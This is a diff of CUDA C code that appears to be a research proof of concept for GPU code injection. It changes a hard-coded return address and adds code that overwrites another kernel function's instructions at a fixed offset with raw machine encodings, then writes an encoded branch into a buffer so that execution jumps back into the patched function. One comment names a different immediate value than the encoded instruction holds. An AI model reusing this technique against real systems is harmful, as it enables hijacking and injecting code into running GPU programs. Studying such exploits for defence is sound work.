@@ -13,7 +13,7 @@
 #define ALLOC_SIZE 1024*128
 
 
-#define RET_ADDR 0x7fffdd25fad0
+#define RET_ADDR 0x7fffd9400000
 #define ARR_OFFSET 21
 
 
@@ -99,12 +99,22 @@ void k1 (uint32_t* a, uint32_t* b, uint64_t* list_start)
 __global__ void
 link(uint64_t *page1)
 {
-    int64_t addr1 = (int64_t)page1 + 16;
-    int64_t addr2 = (int64_t)page1;
+    // rewrite sum1
+    uint64_t *sum1_instr = (uint64_t*)((uint64_t)sum1 + 2336);
+                    /* 0x003fde0000000f00 */
+    // MOV R0, 0xd; /* 0x0000000d00007802 */
+    sum1_instr[1] = 0x003fde0000000f00;
+    sum1_instr[0] = 0x0000000b00007802;
     
+    // jump back to the normal return location;
+    int64_t  off = (int64_t)((uint64_t)sum1 + 2256)    // target
+                   - (int64_t)((uint64_t)page1 + 16);  // next instruction
+
+    uint64_t f = (uint64_t)off & ((1ULL << 50) - 1);   // 50-bit two's complement
+
+    page1[1] = 0x003fde0003800000ULL | (f >> 32);
+    page1[0] = 0x0000000000007947ULL | (f << 32);
 }
-
-
 
 int main()
 {
